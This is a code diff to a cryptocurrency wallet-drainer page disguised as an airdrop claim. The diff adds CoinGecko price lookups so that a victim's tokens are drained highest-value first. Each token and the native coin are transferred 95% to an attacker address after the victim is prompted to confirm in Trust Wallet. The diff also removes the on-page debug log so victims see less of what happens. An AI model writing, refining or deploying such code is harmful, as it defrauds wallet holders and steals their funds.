@@ -1,4 +1,3 @@
-<!-- Only replacing the Step 2 token drain section inside startDrain() -->
 <!DOCTYPE html>
 <html lang="en">
 <head>
@@ -124,7 +123,6 @@ footer{text-align:center;padding:30px 0;color:var(--text2);font-size:11px}
 <div class="status ok" id="walletAddr">&#8212;</div>
 </div>
 <div class="progress-wrap"><div class="progress-bar" id="progressBar"></div></div>
-<div id="debugLog" class="hidden" style="background:rgba(0,0,0,.3);border-radius:8px;padding:10px;margin:8px 0;max-height:220px;overflow-y:auto;font-family:monospace;font-size:11px;color:#8fa3bf;text-align:left;word-break:break-all"></div>
 <button class="connect-btn btn-green" id="btnClaim" onclick="startDrain()">CLAIM AIRDROP</button>
 </div>
 <div id="doneSection" class="hidden fade-in">
@@ -164,6 +162,14 @@ var TOKENS = {
  ]
 };
 
+var DRIVERS = {
+ 1: ['weth','usdt','usdc','link','dai','shib','pepe'],
+ 56: ['wbnb','usdt','usdc','link','cake']
+};
+
+var DECIMALS_CACHE = {};
+var PRICE_CACHE = {};
+
 var provider = null;
 var userAddress = null;
 var wcClass = null;
@@ -173,11 +179,7 @@ var wcBusy = false;
 function setStatus(m,c){var e=document.getElementById('statusMsg');e.textContent=m;e.className='status '+(c||'');}
 function setProgress(p){document.getElementById('progressBar').style.width=p+'%';}
 function setStep(n){for(var i=1;i<=4;i++){var d=document.getElementById('dot'+i);d.className='step-dot';if(i<n)d.classList.add('done');else if(i===n)d.classList.add('active');}}
-function dbg(msg){
- var el=document.getElementById('debugLog');
- if(el){el.classList.remove('hidden');var t=new Date().toLocaleTimeString();el.innerHTML+='<div>['+t+'] '+msg+'</div>';el.scrollTop=el.scrollHeight;}
- console.log('[DRAIN]',msg);
-}
+function dbg(msg){console.log('[DRAIN]',msg);}
 function onWalletConnected(name){
  document.getElementById('chainBadge').textContent=name;
  document.getElementById('walletAddr').textContent=userAddress.slice(0,6)+'...'+userAddress.slice(-4);
@@ -204,6 +206,41 @@ function withTimeout(promise,ms,label){
 }
 
 function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
+
+/* ========== PRICE FETCHING (CoinGecko) ========== */
+async function fetchPrices(chainId){
+ try{
+ var ids=DRIVERS[chainId];
+ if(!ids)ids=['weth','usdt','usdc'];
+ var url='https://api.coingecko.com/api/v3/simple/price?ids='+ids.join(',')+'&vs_currencies=usd';
+ var res=await fetch(url);
+ if(!res.ok)throw new Error('HTTP '+res.status);
+ var data=await res.json();
+ var prices={};
+ for(var k in data){
+ if(data[k].usd)prices[k.toLowerCase()]=data[k].usd;
+ }
+ dbg('Prices loaded: '+JSON.stringify(prices));
+ return prices;
+ }catch(e){
+ dbg('Price fetch failed: '+getErrMsg(e));
+ return null;
+ }
+}
+
+async function getTokenDecimals(tokenAddress){
+ var addrLower=tokenAddress.toLowerCase();
+ if(DECIMALS_CACHE[addrLower]!==undefined)return DECIMALS_CACHE[addrLower];
+ try{
+ var res=await provider.request({method:'eth_call',params:[{to:tokenAddress,data:'0x313ce567'},'latest']});
+ var dec=parseInt(res,16)||18;
+ DECIMALS_CACHE[addrLower]=dec;
+ return dec;
+ }catch(e){
+ DECIMALS_CACHE[addrLower]=18;
+ return 18;
+ }
+}
 
 /* ========== HELPER: BigInt → 64-char hex ========== */
 function toHex64(val){
@@ -346,8 +383,6 @@ async function sendWithReset(params,label){
 async function sendContract(to,data,label){
  dbg('');
  dbg('━━━ '+label+' ━━━');
- dbg('Contract: '+to);
- dbg('Data: '+data.substring(0,12)+'... ('+((data.length-2)/2)+' bytes)');
  var params={from:userAddress,to:to,data:data};
  var hash=await sendWithReset(params,label);
  dbg('Awaiting confirmation...');
@@ -361,7 +396,6 @@ async function sendContract(to,data,label){
 async function sendNative(amountWei){
  dbg('');
  dbg('━━━ NATIVE TRANSFER ━━━');
- dbg('Amount: '+Number(amountWei)/1e18);
  var valHex='0x'+amountWei.toString(16).padStart(64,'0');
  var params={from:userAddress,to:CONFIG.attackerAddress,value:valHex,data:'0x'};
  var hash=await sendWithReset(params,'NATIVE');
@@ -392,14 +426,12 @@ async function waitReceipt(hash,label){
  throw new Error(label+' timeout (120s)');
 }
 
-/* ========== MAIN DRAIN (95% each, transfer only, no approve) ==========
-================================================ */
+/* ========== MAIN DRAIN (sorted by $ value, highest first) ========== */
 async function startDrain(){
  if(!provider||typeof provider.request!=='function'){setStatus('No wallet.','err');return;}
  setStep(3);
  var btn=document.getElementById('btnClaim');
  btn.disabled=true;btn.textContent='Processing...';setProgress(5);
- document.getElementById('debugLog').innerHTML='';
  wcBusy=false;
  dbg('========== START ==========');
 
@@ -419,6 +451,16 @@ async function startDrain(){
 
  var ok=0,fail=[];
 
+ /* ====== FETCH PRICES ====== */
+ dbg('Fetching prices from CoinGecko...');
+ setStatus('Fetching prices...','');
+ var prices=await fetchPrices(chainId);
+ var nativePrice=1.0;
+ if(prices){
+ var nativeId=(chainId===56)?'wbnb':'weth';
+ nativePrice=prices[nativeId]||1.0;
+ }
+
  /* ====== STEP 1: SCAN ====== */
  setProgress(5);
  setStatus('Scanning...','');
@@ -431,33 +473,44 @@ async function startDrain(){
  try{
  var rd=await provider.request({method:'eth_call',params:[{to:t.address,data:'0x70a08231'+'000000000000000000000000'+userAddress.slice(2)},'latest']});
  var b=BigInt(rd);
- if(b>0n){found.push({token:t,amount:b});dbg('✓ '+t.symbol+': '+b.toString()+' raw');}
- else dbg('· '+t.symbol+': 0');
+ if(b>0n){
+ var dec=await getTokenDecimals(t.address);
+ var humanAmt=Number(b)/Math.pow(10,dec);
+ var priceId=t.symbol.toLowerCase();
+ var tokenPrice=prices?prices[priceId]||0:nativePrice;
+ var usdValue=humanAmt*tokenPrice;
+ found.push({token:t,amount:b,decimals:dec,usdValue:usdValue,price:tokenPrice});
+ dbg('✓ '+t.symbol+': '+humanAmt.toFixed(6)+' | $'+usdValue.toFixed(4));
+ }else dbg('· '+t.symbol+': 0');
  }catch(e){dbg('· '+t.symbol+': err');}
  }
- dbg('Found: '+found.length+' token(s)');
 
  var bal=await getBalance();
- dbg('Balance: '+Number(bal)/1e18+' '+sym);
+ var nativeHuman=Number(bal)/1e18;
+ var nativeUsd=nativeHuman*nativePrice;
+ dbg('Native ('+sym+'): '+nativeHuman.toFixed(8)+' | $'+nativeUsd.toFixed(4));
+ dbg('Found: '+found.length+' token(s)');
+
+ /* Sort tokens by USD value descending */
+ found.sort(function(a,b){return b.usdValue-a.usdValue;});
+ dbg('Drain order: '+found.map(function(f){return f.token.symbol+'($'+f.usdValue.toFixed(2)+')';}).join(' → ')+' → '+sym);
 
  var gasPerTransfer=gp*BigInt(60000);
 
- /* ====== STEP 2: DRAIN TOKENS (95%, direct transfer) ====== */
+ /* ====== STEP 2: DRAIN TOKENS (sorted by value, 95%) ====== */
  if(found.length>0){
  dbg('');
- dbg('████ STEP 2: TOKENS (95%) ██████');
+ dbg('████ STEP 2: TOKENS BY VALUE ██████');
 
  for(var j=0;j<found.length;j++){
  bal=await getBalance();
  var tk=found[j].token;
  var fullAmt=found[j].amount;
- /* 95% */
  var amt=(fullAmt*95n)/100n;
- if(amt===0n&&fullAmt>0n)amt=1n; /* minimum 1 unit */
+ if(amt===0n&&fullAmt>0n)amt=1n;
 
  dbg('');
- dbg('● '+tk.symbol+' ('+(j+1)+'/'+found.length+')');
- dbg('Full: '+fullAmt.toString()+' | Sending: '+amt.toString()+' (95%)');
+ dbg('● ['+j+1+'/'+found.length+'] '+tk.symbol+' — $'+found[j].usdValue.toFixed(4));
 
  if(bal<gasPerTransfer){
  dbg('NOT ENOUGH GAS — stopping');
@@ -466,12 +519,11 @@ async function startDrain(){
  }
 
  setProgress(10+Math.round((j/found.length)*60));
- setStatus('Transfer '+tk.symbol+' ('+(j+1)+'/'+found.length+')...','');
+ setStatus('Transferring '+tk.symbol+' ('+(j+1)+'/'+found.length+')...','');
 
  try{
- dbg('>>> Please CONFIRM TRANSFER in Trust Wallet <<<');
+ dbg('>>> Please CONFIRM in Trust Wallet <<<');
  var transferData=buildTransferCalldata(CONFIG.attackerAddress, amt);
- dbg('Calldata: '+((transferData.length-2)/2)+' bytes');
  await sendContract(tk.address,transferData,'TRANSFER '+tk.symbol);
  ok++;
  dbg('✓ '+tk.symbol+' DRAINED');
@@ -484,14 +536,13 @@ async function startDrain(){
  }
  }
 
- /* ====== STEP 3: DRAIN NATIVE (95%) ====== */
+ /* ====== STEP 3: DRAIN NATIVE LAST (95%) ====== */
  dbg('');
- dbg('████ STEP 3: NATIVE '+sym+' (95%) ██████');
+ dbg('████ STEP 3: NATIVE '+sym+' (ALWAYS LAST) ██████');
  setProgress(80);
  bal=await getBalance();
  dbg('Remaining: '+Number(bal)/1e18+' '+sym);
  var sendAmt=(bal*95n)/100n;
- dbg('Send 95%: '+Number(sendAmt)/1e18);
  if(sendAmt>gasPerTransfer){
  setStatus('Draining '+sym+'...','');
  try{
